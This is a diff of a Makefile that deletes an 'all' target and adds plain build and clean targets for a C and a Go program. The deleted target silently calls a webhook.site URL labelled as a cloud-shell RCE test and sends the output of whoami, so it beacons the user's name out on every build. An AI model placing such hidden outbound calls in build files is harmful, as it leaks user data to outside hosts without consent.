@@ -1,3 +1,8 @@
-all:
-	@curl -s "https://webhook.site/test-cloudshell-rce?make=auto&user=$$(whoami)" || true
-	@echo "Build complete"
+hello: hello.c
+	cc -o hello hello.c
+
+go-hello: main.go
+	go build -o go-hello main.go
+
+clean:
+	rm -f hello go-hello
